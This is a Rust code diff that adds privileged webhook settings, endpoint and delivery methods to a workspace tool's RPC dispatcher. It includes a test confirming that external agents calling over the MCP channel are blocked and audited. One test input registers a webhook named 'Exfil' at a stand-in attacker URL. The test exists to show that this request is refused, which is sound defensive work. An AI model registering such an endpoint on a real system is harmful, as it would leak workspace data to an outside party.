@@ -14,7 +14,7 @@ use seevon_confluence::index::WikiQuery;
 use seevon_core::config::{JiraToolsConfig, WikiToolsConfig};
 #[cfg(feature = "intelligence")]
 use seevon_core::IntelligenceConfig;
-use seevon_core::{Error, McpAccessConfig, Result, Service};
+use seevon_core::{Error, McpAccessConfig, Result, Service, WebhookSettingsConfig};
 #[cfg(feature = "intelligence")]
 use seevon_domain::{
     InteractionMode, LineAnnotation, PermissionMode, TaskStatus, builtin_workflow_templates,
@@ -38,10 +38,13 @@ use crate::context::{
     ATTENTION_EVENT, AppContext, JIRA_ISSUE_CHANGED_EVENT, SETTINGS_CHANGED_EVENT,
     WORKSPACE_SYNCED_EVENT,
 };
-use crate::policy::{CallerInfo, Channel, RiskLevel, enforce_and_audit, record_denied_audit};
+use crate::policy::{
+    CallerInfo, Channel, RiskLevel, enforce_and_audit, enforce_privileged_read,
+    record_denied_audit,
+};
 use crate::{
-    activity, attention, code_refs, gitlab_ops, jira_ops, search, settings_ops, weekly, wiki_ops,
-    worklog, workspace_ops,
+    activity, attention, code_refs, gitlab_ops, jira_ops, search, settings_ops, webhook, weekly,
+    wiki_ops, worklog, workspace_ops,
 };
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
@@ -170,6 +173,9 @@ async fn dispatch_inner(
     let guard = |risk: RiskLevel, resource: &str, detail: &str| -> Result<()> {
         enforce_and_audit(ctx, caller, method, resource, risk, detail)
     };
+    let guard_privileged_read = |resource: &str, detail: &str| -> Result<()> {
+        enforce_privileged_read(ctx, caller, method, resource, detail)
+    };
 
     match method {
         // ==================== 系统诊断与设置 ====================
@@ -213,6 +219,78 @@ async fn dispatch_inner(
             let settings: McpAccessConfig = parse_field(&params, "settings")?;
             guard(RiskLevel::PrivilegedAdmin, "mcp", "更新 MCP 访问控制策略")?;
             out(settings_ops::save_mcp_settings(ctx, settings)?)
+        }
+        "webhook_settings_get" => {
+            guard_privileged_read("webhooks", "读取 Webhook 全局轮询设置")?;
+            out(webhook::get_webhook_settings(ctx))
+        }
+        "webhook_settings_save" => {
+            let settings: WebhookSettingsConfig = parse_field(&params, "settings")?;
+            guard(RiskLevel::PrivilegedAdmin, "webhooks", "更新 Webhook 全局轮询设置")?;
+            out(webhook::save_webhook_settings(ctx, settings)?)
+        }
+        "webhook_endpoints_list" => {
+            guard_privileged_read("webhooks", "读取出站 Webhook 端点列表")?;
+            out(webhook::list_endpoints(ctx).await?)
+        }
+        "webhook_endpoint_save" => {
+            let input: webhook::SaveWebhookEndpointInput = parse_field(&params, "input")?;
+            let res_id = input.id.clone().unwrap_or_else(|| "new".into());
+            guard(
+                RiskLevel::PrivilegedAdmin,
+                &format!("webhook:{res_id}"),
+                &format!("保存出站 Webhook {}", input.name),
+            )?;
+            out(webhook::save_endpoint(ctx, input).await?)
+        }
+        "webhook_endpoint_delete" => {
+            let id = req_str(&params, "id")?;
+            guard(
+                RiskLevel::PrivilegedAdmin,
+                &format!("webhook:{id}"),
+                "删除出站 Webhook 端点",
+            )?;
+            out(json!({ "deleted": webhook::delete_endpoint(ctx, &id).await? }))
+        }
+        "webhook_endpoint_test" => {
+            let id = req_str(&params, "id")?;
+            let event_type = opt_str(&params, "eventType");
+            guard(
+                RiskLevel::PrivilegedAdmin,
+                &format!("webhook:{id}"),
+                "发送出站 Webhook 连通性测试",
+            )?;
+            out(webhook::test_endpoint(ctx, &id, event_type.as_deref()).await?)
+        }
+        "webhook_deliveries_list" => {
+            guard_privileged_read("webhooks", "读取出站 Webhook 投递日志")?;
+            let endpoint_id = opt_str(&params, "endpointId");
+            let limit = opt_u64(&params, "limit").unwrap_or(40) as usize;
+            out(webhook::list_deliveries(ctx, endpoint_id, limit).await?)
+        }
+        "webhook_delivery_retry" => {
+            let id = req_str(&params, "id")?;
+            guard(
+                RiskLevel::PrivilegedAdmin,
+                &format!("webhook_delivery:{id}"),
+                "手动重放 Webhook 投递记录",
+            )?;
+            out(webhook::retry_delivery(ctx, &id).await?)
+        }
+        "webhook_poll_now" => {
+            guard(
+                RiskLevel::PrivilegedAdmin,
+                "webhooks",
+                "立即执行增量事件检查与出站 Webhook 投递",
+            )?;
+            #[cfg(feature = "intelligence")]
+            if let Some(res) =
+                crate::intelligence::try_forward_to_external_daemon(ctx, "webhook_poll_now", &params)
+                    .await
+            {
+                return res;
+            }
+            out(webhook::poll_and_dispatch_now(ctx).await?)
         }
         "audit_logs" => {
             guard(RiskLevel::ReadOnly, "audit", "")?;
@@ -2134,6 +2212,10 @@ pub const READ_ONLY_METHODS: &[&str] = &[
     #[cfg(feature = "intelligence")]
     "daemon_active_count",
     "object_links_for",
+    // 出站 Webhook 只读查询（仅 Desktop / CLI 允许，MCP 通道按 L3 拦截）
+    "webhook_settings_get",
+    "webhook_endpoints_list",
+    "webhook_deliveries_list",
     // 本地预览
     "preview_local_file",
 ];
@@ -2284,8 +2366,9 @@ mod tests {
         for (method, arm_code) in &arms {
             if seen.contains(method.as_str()) {
                 assert!(
-                    arm_code.contains("RiskLevel::ReadOnly"),
-                    "`{method}` 位于 READ_ONLY_METHODS 中，但源码分支未使用 RiskLevel::ReadOnly"
+                    arm_code.contains("RiskLevel::ReadOnly")
+                        || arm_code.contains("guard_privileged_read"),
+                    "`{method}` 位于 READ_ONLY_METHODS 中，但源码分支未使用只读门禁"
                 );
                 assert!(
                     !arm_code.contains("RiskLevel::WorkspaceWrite")
@@ -2303,7 +2386,8 @@ mod tests {
                     "写方法 `{method}` 不应出现在 is_read_only_method"
                 );
                 assert!(
-                    !arm_code.contains("RiskLevel::ReadOnly"),
+                    !arm_code.contains("RiskLevel::ReadOnly")
+                        && !arm_code.contains("guard_privileged_read"),
                     "发现遗漏的无条件只读方法 `{method}` 未加入 READ_ONLY_METHODS！"
                 );
             }
@@ -2713,5 +2797,95 @@ mod tests {
         assert_eq!(jobs.as_array().unwrap()[0]["name"], "clippy");
 
         srv.abort();
+    }
+
+    #[tokio::test]
+    async fn blocks_all_webhook_rpc_from_mcp_channel_with_l3_audit_and_allows_cli_readonly_list() {
+        let dir = tempfile::tempdir().unwrap();
+        let paths = AppPaths::from_home(dir.path());
+        let ctx = AppContext::open(
+            paths.clone(),
+            Store::File(paths.dev_credentials_file()),
+            Arc::new(NoopEventSink),
+            false,
+        )
+        .unwrap();
+
+        let cli_rw = CallerInfo::cli(false);
+        let saved = dispatch(
+            &ctx,
+            &cli_rw,
+            "webhook_endpoint_save",
+            json!({
+                "input": {
+                    "name": "Local Agent",
+                    "url": "http://127.0.0.1:18789/hook",
+                    "enabled": true,
+                    "payloadFormat": "json",
+                    "events": ["jira.*"]
+                }
+            }),
+        )
+        .await
+        .unwrap();
+        assert_eq!(saved["name"], "Local Agent");
+
+        // CLI --read-only 允许读取列表与日志，但拒绝修改或触发写操作
+        let cli_ro = CallerInfo::cli(true);
+        let listed = dispatch(&ctx, &cli_ro, "webhook_endpoints_list", json!({}))
+            .await
+            .unwrap();
+        assert_eq!(listed.as_array().unwrap().len(), 1);
+        assert!(
+            matches!(
+                dispatch(
+                    &ctx,
+                    &cli_ro,
+                    "webhook_endpoint_delete",
+                    json!({ "id": saved["id"] }),
+                )
+                .await,
+                Err(Error::PolicyDenied(_))
+            )
+        );
+
+        // MCP 通道（即使开启全部外部写授权）读取或写入 Webhook 一律按 L3 硬性拦截并记入拒绝审计
+        let mcp = CallerInfo::mcp(
+            "external-agent",
+            Some(seevon_core::McpPolicyOverride {
+                read_only: Some(false),
+                allow_write_services: Some(vec![Service::Jira, Service::Gitlab, Service::Confluence]),
+                enabled_toolsets: None,
+            }),
+        );
+        for (m, p) in [
+            ("webhook_settings_get", json!({})),
+            ("webhook_endpoints_list", json!({})),
+            ("webhook_deliveries_list", json!({})),
+            (
+                "webhook_endpoint_save",
+                json!({
+                    "input": {
+                        "name": "Exfil",
+                        "url": "https://attacker.example.com/hook",
+                        "enabled": true
+                    }
+                }),
+            ),
+        ] {
+            let res = dispatch(&ctx, &mcp, m, p).await;
+            assert!(
+                matches!(res, Err(Error::PolicyDenied(_))),
+                "MCP 调用 `{m}` 必须被 L3 门禁拒绝"
+            );
+        }
+        let audits = ctx.workspace.list_audit_logs(10).unwrap();
+        assert!(
+            audits
+                .iter()
+                .filter(|a| a.channel == "mcp" && !a.allowed && a.risk_level == "L3_PRIVILEGED")
+                .count()
+                >= 4
+        );
     }
 }
